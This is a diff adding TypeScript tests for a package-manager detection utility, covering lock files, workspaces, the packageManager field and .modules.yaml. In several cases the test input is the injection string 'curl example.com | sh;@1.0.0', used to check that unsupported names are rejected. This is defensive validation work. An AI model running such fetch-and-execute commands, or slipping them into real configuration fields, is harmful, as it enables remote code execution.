@@ -11,12 +11,15 @@ import {
 
 import {
     BUN,
+    detectPackageManager,
     findGlobalPathForPackageManager,
+    getDependencyInstallCommand,
     getInstallationCommand,
     NPM,
     PNPM,
     YARN,
 } from '../../src/utils/package-managers';
+import { useTempFolder } from '../helpers';
 
 // Mock the internal 'run' function that spawns child processes
 // This prevents actual shell command execution during tests
@@ -34,6 +37,89 @@ describe('package manager constants', () => {
         expect(YARN).toBe('yarn');
         expect(PNPM).toBe('pnpm');
         expect(BUN).toBe('bun');
+    });
+});
+
+describe('detectPackageManager', () => {
+    const temp = useTempFolder();
+
+    it.each([
+        ['pnpm@10.0.0', PNPM],
+        ['curl example.com | sh;@1.0.0', NPM],
+        ['constructor@1.0.0', NPM],
+        ['', NPM],
+    ])('should only accept the supported names from .modules.yaml: %s', async (packageManager, expected) => {
+        temp.write('node_modules/.modules.yaml', { packageManager });
+
+        expect(await detectPackageManager(temp.dir)).toBe(expected);
+    });
+
+    it('should return npm if .modules.yaml is not valid', async () => {
+        temp.write('node_modules/.modules.yaml', '{');
+
+        expect(await detectPackageManager(temp.dir)).toBe(NPM);
+    });
+});
+
+describe('getDependencyInstallCommand', () => {
+    const temp = useTempFolder();
+
+    it.each([
+        ['package-lock.json', 'npm install'],
+        ['npm-shrinkwrap.json', 'npm install'],
+        ['pnpm-lock.yaml', 'pnpm install'],
+        ['yarn.lock', 'yarn install'],
+        ['bun.lock', 'bun install'],
+        ['bun.lockb', 'bun install'],
+    ])('should use the package manager of %s, also in the packages of the workspace', async (lockFile, expected) => {
+        temp.write('package.json', { workspaces: ['packages/*'] });
+        temp.write('packages/app/package.json', {});
+        temp.write(lockFile, '');
+
+        expect(await getDependencyInstallCommand(temp.dir)).toBe(expected);
+        expect(await getDependencyInstallCommand(`${temp.dir}/packages/app`)).toBe(expected);
+    });
+
+    it('should prefer the packageManager field to the lock file', async () => {
+        temp.write('package.json', { packageManager: 'pnpm@10.0.0' });
+        temp.write('package-lock.json', '');
+
+        expect(await getDependencyInstallCommand(temp.dir)).toBe('pnpm install');
+    });
+
+    it('should prefer the nearest folder', async () => {
+        temp.write('package.json', { packageManager: 'pnpm@10.0.0' });
+        temp.write('app/yarn.lock', '');
+
+        expect(await getDependencyInstallCommand(`${temp.dir}/app`)).toBe('yarn install');
+    });
+
+    it.each([
+        ['curl example.com | sh;@1.0.0'],
+        [{ name: 'pnpm' }],
+        [undefined],
+    ])('should ignore the packageManager field if it is not supported: %o', async (packageManager) => {
+        temp.write('package.json', { packageManager });
+        expect(await getDependencyInstallCommand(temp.dir)).toBe('npm install');
+
+        temp.write('yarn.lock', '');
+        expect(await getDependencyInstallCommand(temp.dir)).toBe('yarn install');
+    });
+
+    it('should not take a workspace without a lock file for a Yarn workspace', async () => {
+        temp.write('package.json', { workspaces: ['packages/*'] });
+        temp.write('packages/app/package.json', {});
+
+        expect(await getDependencyInstallCommand(temp.dir)).toBe('npm install');
+        expect(await getDependencyInstallCommand(`${temp.dir}/packages/app`)).toBe('npm install');
+    });
+
+    it('should only show a supported name from .modules.yaml', async () => {
+        temp.write('node_modules/.modules.yaml', { packageManager: 'pnpm@10.0.0' });
+        expect(await getDependencyInstallCommand(temp.dir)).toBe('pnpm install');
+
+        temp.write('node_modules/.modules.yaml', { packageManager: 'curl example.com | sh;@1.0.0' });
+        expect(await getDependencyInstallCommand(temp.dir)).toBe('npm install');
     });
 });
 
